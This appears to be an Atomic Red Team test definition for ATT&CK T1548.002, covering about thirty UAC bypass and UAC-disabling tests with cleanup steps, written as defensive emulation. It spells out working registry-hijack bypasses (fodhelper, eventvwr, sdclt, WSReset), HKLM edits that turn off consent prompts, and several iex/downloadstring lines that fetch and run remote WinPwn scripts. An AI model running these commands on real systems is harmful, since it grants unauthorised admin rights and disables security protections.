@@ -1,0 +1,546 @@
+technique_id: T1548.002
+name: 'Abuse Elevation Control Mechanism: Bypass User Account Control'
+platform: windows
+tests:
+- name: Bypass UAC using Event Viewer (cmd)
+  description: 'Bypasses User Account Control using Event Viewer and a relevant Windows
+    Registry modification. More information here - https://enigma0x3.net/2016/08/15/fileless-uac-bypass-using-eventvwr-exe-and-registry-hijacking/
+
+    Upon execution command prompt should be launched with administrative privileges.'
+  command: 'reg.exe add hkcu\software\classes\mscfile\shell\open\command /ve /d "#{executable_binary}"
+    /f
+
+    cmd.exe /c eventvwr.msc
+
+    '
+  cleanup: 'reg.exe delete hkcu\software\classes\mscfile /f >nul 2>&1
+
+    '
+  input_arguments:
+    executable_binary:
+      description: Binary to execute with UAC Bypass
+      type: path
+      default: C:\Windows\System32\cmd.exe
+- name: Bypass UAC using Event Viewer (PowerShell)
+  description: 'PowerShell code to bypass User Account Control using Event Viewer
+    and a relevant Windows Registry modification. More information here - https://enigma0x3.net/2016/08/15/fileless-uac-bypass-using-eventvwr-exe-and-registry-hijacking/
+
+    Upon execution command prompt should be launched with administrative privalages'
+  command: 'New-Item "HKCU:\software\classes\mscfile\shell\open\command" -Force
+
+    Set-ItemProperty "HKCU:\software\classes\mscfile\shell\open\command" -Name "(default)"
+    -Value "#{executable_binary}" -Force
+
+    Start-Process "C:\Windows\System32\eventvwr.msc"
+
+    '
+  cleanup: 'Remove-Item "HKCU:\software\classes\mscfile" -force -Recurse -ErrorAction
+    Ignore
+
+    '
+  input_arguments:
+    executable_binary:
+      description: Binary to execute with UAC Bypass
+      type: path
+      default: C:\Windows\System32\cmd.exe
+- name: Bypass UAC using Fodhelper
+  description: 'Bypasses User Account Control using the Windows 10 Features on Demand
+    Helper (fodhelper.exe). Requires Windows 10.
+
+    Upon execution, "The operation completed successfully." will be shown twice and
+    command prompt will be opened.'
+  command: 'reg.exe add hkcu\software\classes\ms-settings\shell\open\command /ve /d
+    "#{executable_binary}" /f
+
+    reg.exe add hkcu\software\classes\ms-settings\shell\open\command /v "DelegateExecute"
+    /f
+
+    fodhelper.exe
+
+    '
+  cleanup: 'reg.exe delete hkcu\software\classes\ms-settings /f >nul 2>&1
+
+    '
+  input_arguments:
+    executable_binary:
+      description: Binary to execute with UAC Bypass
+      type: path
+      default: C:\Windows\System32\cmd.exe
+- name: Bypass UAC using Fodhelper - PowerShell
+  description: 'PowerShell code to bypass User Account Control using the Windows 10
+    Features on Demand Helper (fodhelper.exe). Requires Windows 10.
+
+    Upon execution command prompt will be opened.'
+  command: 'New-Item "HKCU:\software\classes\ms-settings\shell\open\command" -Force
+
+    New-ItemProperty "HKCU:\software\classes\ms-settings\shell\open\command" -Name
+    "DelegateExecute" -Value "" -Force
+
+    Set-ItemProperty "HKCU:\software\classes\ms-settings\shell\open\command" -Name
+    "(default)" -Value "#{executable_binary}" -Force
+
+    Start-Process "C:\Windows\System32\fodhelper.exe"
+
+    '
+  cleanup: 'Remove-Item "HKCU:\software\classes\ms-settings" -force -Recurse -ErrorAction
+    Ignore
+
+    '
+  input_arguments:
+    executable_binary:
+      description: Binary to execute with UAC Bypass
+      type: path
+      default: C:\Windows\System32\cmd.exe
+- name: Bypass UAC using ComputerDefaults (PowerShell)
+  description: 'PowerShell code to bypass User Account Control using ComputerDefaults.exe
+    on Windows 10
+
+    Upon execution administrative command prompt should open'
+  command: 'New-Item "HKCU:\software\classes\ms-settings\shell\open\command" -Force
+
+    New-ItemProperty "HKCU:\software\classes\ms-settings\shell\open\command" -Name
+    "DelegateExecute" -Value "" -Force
+
+    Set-ItemProperty "HKCU:\software\classes\ms-settings\shell\open\command" -Name
+    "(default)" -Value "#{executable_binary}" -Force
+
+    Start-Process "C:\Windows\System32\ComputerDefaults.exe"
+
+    '
+  cleanup: 'Remove-Item "HKCU:\software\classes\ms-settings" -force -Recurse -ErrorAction
+    Ignore
+
+    '
+  input_arguments:
+    executable_binary:
+      description: Binary to execute with UAC Bypass
+      type: path
+      default: C:\Windows\System32\cmd.exe
+- name: Bypass UAC by Mocking Trusted Directories
+  description: 'Creates a fake "trusted directory" and copies a binary to bypass UAC.
+    The UAC bypass may not work on fully patched systems
+
+    Upon execution the directory structure should exist if the system is patched,
+    if unpatched Microsoft Management Console should launch'
+  command: 'mkdir "\\?\C:\Windows \System32\"
+
+    copy "#{executable_binary}" "\\?\C:\Windows \System32\mmc.exe"
+
+    mklink c:\testbypass.exe "\\?\C:\Windows \System32\mmc.exe"
+
+    '
+  cleanup: 'rd "\\?\C:\Windows \" /S /Q >nul 2>nul
+
+    del "c:\testbypass.exe" >nul 2>nul
+
+    '
+  input_arguments:
+    executable_binary:
+      description: Binary to execute with UAC Bypass
+      type: path
+      default: C:\Windows\System32\cmd.exe
+- name: Bypass UAC using sdclt DelegateExecute
+  description: 'Bypasses User Account Control using a fileless method, registry only.
+
+    Upon successful execution, sdclt.exe will spawn cmd.exe to spawn notepad.exe
+
+    [Reference - sevagas.com](http://blog.sevagas.com/?Yet-another-sdclt-UAC-bypass)
+
+    Adapted from [MITRE ATT&CK Evals](https://github.com/mitre-attack/attack-arsenal/blob/66650cebd33b9a1e180f7b31261da1789cdceb66/adversary_emulation/APT29/CALDERA_DIY/evals/payloads/stepFourteen_bypassUAC.ps1)'
+  command: 'New-Item -Force -Path "HKCU:\Software\Classes\Folder\shell\open\command"
+    -Value ''#{command_to_execute}''
+
+    New-ItemProperty -Force -Path "HKCU:\Software\Classes\Folder\shell\open\command"
+    -Name "DelegateExecute"
+
+    Start-Process -FilePath $env:windir\system32\sdclt.exe
+
+    Start-Sleep -s 3
+
+    '
+  cleanup: 'Remove-Item -Path "HKCU:\Software\Classes\Folder" -Recurse -Force -ErrorAction
+    Ignore
+
+    '
+  input_arguments:
+    command_to_execute:
+      description: Command to execute
+      type: string
+      default: cmd.exe /c notepad.exe
+- name: Disable UAC using reg.exe
+  description: 'Disable User Account Conrol (UAC) using the builtin tool reg.exe by
+    changing its registry key
+
+    HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\EnableLUA from
+    1 to 0'
+  command: 'reg.exe ADD HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System
+    /v EnableLUA /t REG_DWORD /d 0 /f
+
+    '
+  cleanup: 'reg.exe ADD HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System
+    /v EnableLUA /t REG_DWORD /d 1 /f
+
+    '
+  input_arguments: {}
+- name: Bypass UAC using SilentCleanup task
+  description: 'Bypass UAC using SilentCleanup task on Windows 8-10 using bat file
+    from https://www.reddit.com/r/hacking/comments/ajtrws/bypassing_highest_uac_level_windows_810/
+
+
+    There is an auto-elevated task called SilentCleanup located in %windir%\system32\cleanmgr.exe
+    This can be abused to elevate any file with Administrator privileges without prompting
+    UAC (even highest level).
+
+
+    For example, we can set the windir registry kye to: "cmd /k REM "
+
+
+    And forcefully run SilentCleanup task:
+
+
+    schtasks /run /tn \Microsoft\Windows\DiskCleanup\SilentCleanup /I
+
+
+    REM will tell it to ignore everything after %windir% and treat it just as a NOTE.
+    Therefore just executing cmd with admin privs.'
+  command: '"#{file_path}"
+
+    '
+  cleanup: ''
+  input_arguments:
+    file_path:
+      description: Path to the bat file
+      type: string
+      default: PathToAtomicsFolder\T1548.002\src\T1548.002.bat
+- name: UACME Bypass Method 23
+  description: "Executes User Account Control Bypass according to the methods listed\
+    \ below. Upon successful execution you should see event viewer load and two administrative\
+    \ command prompts.\nNote: The cleanup_command's which kill the spawned cmd and\
+    \ event viewer processes only work if run as admin.\n\nAuthor: Leo Davidson derivative\n\
+    \nType:\tDll Hijack\n\nMethod: IFileOperation\n\nTarget:\t\\system32\\pkgmgr.exe\n\
+    \nComponent: DismCore.dll\n\nImplementation:\tucmDismMethod\n\nUCM Method:\tUacMethodDISM\n\
+    \nhttps://github.com/hfiref0x/UACME"
+  command: '"#{uacme_exe}"
+
+    '
+  cleanup: 'powershell Stop-Process -Name cmd -Force -ErrorAction Ignore
+
+    powershell Stop-Process -Name mmc -Force -ErrorAction Ignore
+
+    '
+  input_arguments:
+    uacme_exe:
+      description: Path to uacme executable
+      type: path
+      default: PathToAtomicsFolder\..\ExternalPayloads\uacme\23 Akagi64.exe
+- name: UACME Bypass Method 31
+  description: "Executes User Account Control Bypass according to the methods listed\
+    \ below. Upon successful execution you should see event viewer load and two administrative\
+    \ command prompts.\nNote: The cleanup_command's which kill the spawned cmd and\
+    \ event viewer processes only work if run as admin.\n\nAuthor: Enigma0x3\n\nType:\t\
+    Shell API\n\nMethod: Registry key manipulation\n\nTarget:\t\\system32\\sdclt.exe\n\
+    \nComponent: Attacker defined\n\nImplementation:\tucmSdcltIsolatedCommandMethod\n\
+    \nUCM Method:\tUacMethodShellSdclt\n\nhttps://github.com/hfiref0x/UACME"
+  command: '"#{uacme_exe}"
+
+    '
+  cleanup: 'powershell Stop-Process -Name cmd -Force -ErrorAction Ignore
+
+    powershell Stop-Process -Name mmc -Force -ErrorAction Ignore
+
+    '
+  input_arguments:
+    uacme_exe:
+      description: Path to uacme executable
+      type: path
+      default: PathToAtomicsFolder\..\ExternalPayloads\uacme\31 Akagi64.exe
+- name: UACME Bypass Method 33
+  description: "Executes User Account Control Bypass according to the methods listed\
+    \ below. Upon successful execution you should see event viewer load and two administrative\
+    \ command prompts.\nNote: The cleanup_command's which kill the spawned cmd and\
+    \ event viewer processes only work if run as admin.\n\nAuthor: winscripting.blog\n\
+    \nType:\tShell API\n\nMethod: Registry key manipulation\n\nTarget:\t\\system32\\\
+    fodhelper.exe\n\nComponent:\tAttacker defined\n\nImplementation:\tucmShellRegModMethod\n\
+    \nUCM Method:\tUacMethodMsSettings2\n\nhttps://github.com/hfiref0x/UACME"
+  command: '"#{uacme_exe}"
+
+    '
+  cleanup: 'powershell Stop-Process -Name cmd -Force -ErrorAction Ignore
+
+    powershell Stop-Process -Name mmc -Force -ErrorAction Ignore
+
+    '
+  input_arguments:
+    uacme_exe:
+      description: Path to uacme executable
+      type: path
+      default: PathToAtomicsFolder\..\ExternalPayloads\uacme\33 Akagi64.exe
+- name: UACME Bypass Method 34
+  description: "Executes User Account Control Bypass according to the methods listed\
+    \ below. Upon successful execution you should see event viewer load and two administrative\
+    \ command prompts.\nNote: The cleanup_command's which kill the spawned cmd and\
+    \ event viewer processes only work if run as admin.\n\nAuthor: James Forshaw\n\
+    \nType:\tShell API\n\nMethod: Environment variables expansion\n\nTarget:\t\\system32\\\
+    svchost.exe via \\system32\\schtasks.exe\n\nComponent:\tAttacker defined\n\nImplementation:\t\
+    ucmDiskCleanupEnvironmentVariable\n\nUCM Method:\tUacMethodDiskSilentCleanup\n\
+    \nhttps://github.com/hfiref0x/UACME"
+  command: '"#{uacme_exe}"
+
+    '
+  cleanup: 'powershell Stop-Process -Name cmd -Force -ErrorAction Ignore
+
+    powershell Stop-Process -Name mmc -Force -ErrorAction Ignore
+
+    '
+  input_arguments:
+    uacme_exe:
+      description: Path to uacme executable
+      type: path
+      default: PathToAtomicsFolder\..\ExternalPayloads\uacme\34 Akagi64.exe
+- name: UACME Bypass Method 39
+  description: "Executes User Account Control Bypass according to the methods listed\
+    \ below. Upon successful execution you should see event viewer load and two administrative\
+    \ command prompts.\nNote: The cleanup_command's which kill the spawned cmd and\
+    \ event viewer processes only work if run as admin.\n\nAuthor: Stefan Kanthak\n\
+    \nType:\tDll Hijack\n\nMethod: .NET Code Profiler\n\nTarget:\t\\system32\\mmc.exe\n\
+    \nComponent:\tAttacker defined\n\nImplementation:\tucmCorProfilerMethod\n\nUCM\
+    \ Method:\tUacMethodCorProfiler\n\nhttps://github.com/hfiref0x/UACME"
+  command: '"#{uacme_exe}"
+
+    '
+  cleanup: 'powershell Stop-Process -Name cmd -Force -ErrorAction Ignore
+
+    powershell Stop-Process -Name mmc -Force -ErrorAction Ignore
+
+    '
+  input_arguments:
+    uacme_exe:
+      description: Path to uacme executable
+      type: path
+      default: PathToAtomicsFolder\..\ExternalPayloads\uacme\39 Akagi64.exe
+- name: UACME Bypass Method 56
+  description: "Executes User Account Control Bypass according to the methods listed\
+    \ below. Upon successful execution you should see event viewer load and two administrative\
+    \ command prompts.\nNote: The cleanup_command's which kill the spawned cmd and\
+    \ event viewer processes only work if run as admin.\n\nAuthor: Hashim Jawad\n\n\
+    Type:\tShell API\n\nMethod: Registry key manipulation\n\nTarget:\t\\system32\\\
+    WSReset.exe\n\nComponent:\tAttacker defined\n\nImplementation:\tucmShellRegModMethod\n\
+    \nUCM Method:\tUacMethodShellWSReset\n\nhttps://github.com/hfiref0x/UACME"
+  command: '"#{uacme_exe}"
+
+    '
+  cleanup: 'powershell Stop-Process -Name cmd -Force -ErrorAction Ignore
+
+    powershell Stop-Process -Name mmc -Force -ErrorAction Ignore
+
+    '
+  input_arguments:
+    uacme_exe:
+      description: Path to uacme executable
+      type: path
+      default: PathToAtomicsFolder\..\ExternalPayloads\uacme\56 Akagi64.exe
+- name: UACME Bypass Method 59
+  description: "Executes User Account Control Bypass according to the methods listed\
+    \ below. Upon successful execution you should see event viewer load and two administrative\
+    \ command prompts.\nNote: The cleanup_command's which kill the spawned cmd and\
+    \ event viewer processes only work if run as admin.\n\nAuthor: James Forshaw\n\
+    \nType:\tAppInfo ALPC\n\nMethod: RAiLaunchAdminProcess and DebugObject\n\nTarget:\t\
+    Attacker defined\n\nComponent:\tAttacker defined\n\nImplementation:\tucmDebugObjectMethod\n\
+    \nUCM Method:\tUacMethodDebugObject\n\nhttps://github.com/hfiref0x/UACME"
+  command: '"#{uacme_exe}"
+
+    '
+  cleanup: 'powershell Stop-Process -Name cmd -Force -ErrorAction Ignore
+
+    powershell Stop-Process -Name mmc -Force -ErrorAction Ignore
+
+    '
+  input_arguments:
+    uacme_exe:
+      description: Path to uacme executable
+      type: path
+      default: PathToAtomicsFolder\..\ExternalPayloads\uacme\59 Akagi64.exe
+- name: UACME Bypass Method 61
+  description: "Executes User Account Control Bypass according to the methods listed\
+    \ below. Upon successful execution you should see event viewer load and two administrative\
+    \ command prompts.\nNote: The cleanup_command's which kill the spawned cmd and\
+    \ event viewer processes only work if run as admin.\n\nAuthor: Enigma0x3/bytecode77\
+    \ derivative by Nassim Asrir\n\nType:\tShell API\n\nMethod: Registry key manipulation\n\
+    \nTarget:\t\\system32\\slui.exe, \\system32\\changepk.exe\n\nComponent:\tAttacker\
+    \ defined\n\nImplementation:\tucmShellRegModMethod\n\nUCM Method:\tUacMethodDebugObject\n\
+    \nhttps://github.com/hfiref0x/UACME"
+  command: '"#{uacme_exe}"
+
+    '
+  cleanup: 'powershell Stop-Process -Name cmd -Force -ErrorAction Ignore
+
+    powershell Stop-Process -Name mmc -Force -ErrorAction Ignore
+
+    '
+  input_arguments:
+    uacme_exe:
+      description: Path to uacme executable
+      type: path
+      default: PathToAtomicsFolder\..\ExternalPayloads\uacme\61 Akagi64.exe
+- name: WinPwn - UAC Magic
+  description: UAC bypass using Magic technique via function of WinPwn
+  command: 'iex(new-object net.webclient).downloadstring(''https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1'')
+
+    UACBypass -noninteractive -command "C:\windows\system32\cmd.exe" -technique magic'
+  cleanup: ''
+  input_arguments: {}
+- name: WinPwn - UAC Bypass ccmstp technique
+  description: UAC bypass using ccmstp technique via function of WinPwn
+  command: 'iex(new-object net.webclient).downloadstring(''https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1'')
+
+    UACBypass -noninteractive -command "C:\windows\system32\calc.exe" -technique ccmstp'
+  cleanup: ''
+  input_arguments: {}
+- name: WinPwn - UAC Bypass DiskCleanup technique
+  description: UAC bypass using DiskCleanup technique via function of WinPwn
+  command: 'iex(new-object net.webclient).downloadstring(''https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1'')
+
+    UACBypass -noninteractive -command "C:\windows\system32\cmd.exe" -technique DiskCleanup'
+  cleanup: ''
+  input_arguments: {}
+- name: WinPwn - UAC Bypass DccwBypassUAC technique
+  description: UAC Bypass DccwBypassUAC technique via function of WinPwn
+  command: iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/obfuscatedps/dccuac.ps1')
+  cleanup: ''
+  input_arguments: {}
+- name: Disable UAC admin consent prompt via ConsentPromptBehaviorAdmin registry key
+  description: "Disable User Account Conrol (UAC) for admin by setting the registry\
+    \ key \nHKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Policies\\System\\\
+    ConsentPromptBehaviorAdmin to 0.\n\n[MedusaLocker Ransomware](https://cloudsek.com/technical-analysis-of-medusalocker-ransomware/),\
+    \ \n[Purple Fox Rootkit](https://blogs.blackberry.com/en/2022/01/threat-thursday-purple-fox-rootkit),\
+    \ \n[Avaddon Ransomware](https://blogs.blackberry.com/en/2021/06/threat-thursday-avaddon-ransomware-uses-ddos-attacks-as-triple-threat)"
+  command: '$orgValue =(Get-ItemProperty HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System
+    -Name ConsentPromptBehaviorAdmin).ConsentPromptBehaviorAdmin
+
+    Set-ItemProperty HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System
+    -Name ConsentPromptBehaviorAdmin -Value 0 -Type Dword -Force'
+  cleanup: 'Set-ItemProperty HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System
+    -Name ConsentPromptBehaviorAdmin -Value $orgValue -Type Dword -Force
+
+    '
+  input_arguments: {}
+- name: UAC Bypass with WSReset Registry Modification
+  description: "The following UAC bypass is focused on a registry key under \"HKCU:\\\
+    Software\\Classes\\AppX82a6gwre4fdg3bt635tn5ctqjf8msdd2\\Shell\\open\\command\"\
+    \ that will trigger a command once wsreset.exe runs. \nThis bypass is limited\
+    \ to Windows 10 1803/1809 and may not run on Server platforms. The registry mod\
+    \ is where interest will be.\nIf successful, the command to run will spawn off\
+    \ wsreset.exe. \n[UAC Bypass in Windows 10 Store Binary](https://0x1.gitlab.io/exploit/UAC-Bypass-in-Windows-10-Store-Binary/)"
+  command: 'New-Item #{commandpath} -Force | Out-Null
+
+    New-ItemProperty -Path #{commandpath} -Name "DelegateExecute" -Value "" -Force
+    | Out-Null
+
+    Set-ItemProperty -Path #{commandpath} -Name "(default)" -Value "#{commandtorun}"
+    -Force -ErrorAction SilentlyContinue | Out-Null
+
+    $Process = Start-Process -FilePath "C:\Windows\System32\WSReset.exe" -WindowStyle
+    Hidden'
+  cleanup: 'Remove-Item #{commandpath} -Recurse -Force
+
+    '
+  input_arguments:
+    commandpath:
+      description: Registry path
+      type: string
+      default: HKCU:\Software\Classes\AppX82a6gwre4fdg3bt635tn5ctqjf8msdd2\Shell\open\command
+    commandtorun:
+      description: Command to run
+      type: string
+      default: C:\Windows\System32\cmd.exe /c start cmd.exe
+- name: Disable UAC - Switch to the secure desktop when prompting for elevation via
+    registry key
+  description: "User Account Control (UAC) is a security mechanism for limiting the\
+    \ elevation of privileges, including administrative accounts, unless authorized.\
+    \ \nThis setting ensures that the elevation prompt is only used in secure desktop\
+    \ mode.\nDisable User Account Conrol (UAC) for secure desktop by setting the registry\
+    \ key HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Policies\\System\\PromptOnSecureDesktop\
+    \ to 0."
+  command: Set-ItemProperty HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System
+    -Name PromptOnSecureDesktop -Value 0 -Type Dword -Force
+  cleanup: 'Set-ItemProperty HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System
+    -Name PromptOnSecureDesktop -Value 1 -Type Dword -Force
+
+    '
+  input_arguments: {}
+- name: Disable UAC notification via registry keys
+  description: This native regarding UACDisableNotify pertains to the notification
+    behavior of UAC. UAC is a critical security feature in Windows that prevents unauthorized
+    changes to the operating system. It prompts the user for permission or an administrator
+    password before allowing actions that could affect the system's operation or change
+    settings that affect other users. The BlotchyQuasar RAT defense evasion activities
+    that the adversary to disable UAC notifications makes it easier for malware and
+    malicious software to execute with elevated privileges. [Article](https://securityintelligence.com/x-force/x-force-hive0129-targeting-financial-institutions-latam-banking-trojan/)
+  command: 'reg add "HKLM\SOFTWARE\Microsoft\Security Center" /v UACDisableNotify
+    /t REG_DWORD /d 1 /f
+
+    '
+  cleanup: 'reg add "HKLM\SOFTWARE\Microsoft\Security Center" /v UACDisableNotify
+    /t REG_DWORD /d 0 /f
+
+    '
+  input_arguments: {}
+- name: Disable ConsentPromptBehaviorAdmin via registry keys
+  description: This native regarding setting ConsentPromptBehaviorAdmin to 0 configures
+    the UAC so that it does not prompt for consent or credentials when actions requiring
+    elevated privileges are performed by users in the administrators group. This means
+    that any operation that would normally trigger a UAC prompt will proceed automatically
+    without user interaction.
+  command: 'reg add "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System"
+    /v ConsentPromptBehaviorAdmin /t REG_DWORD /d 0 /f
+
+    '
+  cleanup: 'reg add "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System"
+    /v ConsentPromptBehaviorAdmin /t REG_DWORD /d 5 /f
+
+    '
+  input_arguments: {}
+- name: UAC bypassed by Utilizing ProgIDs registry.
+  description: This native designed to simulate the UAC bypassed made by ValleyRAT
+    by adding customized ProgIDs registry entry.
+  command: 'reg add "HKEY_CURRENT_USER\Software\Classes\.pwn\Shell\Open\command" /ve
+    /d "C:\Windows\System32\calc.exe" /f
+
+
+    reg add "HKEY_CURRENT_USER\Software\Classes\ms-settings\CurVer" /ve /d ".pwn"
+    /f
+
+
+    echo Triggering fodhelper.exe for potential privilege escalation...
+
+    start fodhelper.exe
+
+    '
+  cleanup: 'reg delete "HKEY_CURRENT_USER\Software\Classes\.pwn\Shell\Open\command"
+    /ve /f
+
+    reg delete "HKEY_CURRENT_USER\Software\Classes\ms-settings\CurVer" /ve /f
+
+    '
+  input_arguments: {}
+- name: Warzone/AveMaria RAT style UAC bypass
+  description: PowerShell code to bypass User Account Control using registry modification
+    and sdclt.exe. sdclt.exe is an auto-elevated binary, and through editing the registry,
+    it can be hijacked and a user-input process can run with those same privileges.
+    Used by the RAT Warzone/AveMaria, most likely patched on modern Windows versions
+  command: 'reg add "HKCU\Software\Classes\Folder\shell\open\command" /d "#{commandtorun}"
+    /f
+
+    reg add HKCU\Software\Classes\Folder\shell\open\command /v "DelegateExecute" /f
+
+    Start-Process -FilePath "C:\Windows\System32\sdclt.exe" -WindowStyle Hidden -PassThru
+
+    '
+  cleanup: 'reg delete "HKCU\Software\Classes\Folder\shell" /f
+
+    '
+  input_arguments:
+    commandtorun:
+      description: Command to run
+      type: string
+      default: C:\Windows\System32\calc.exe
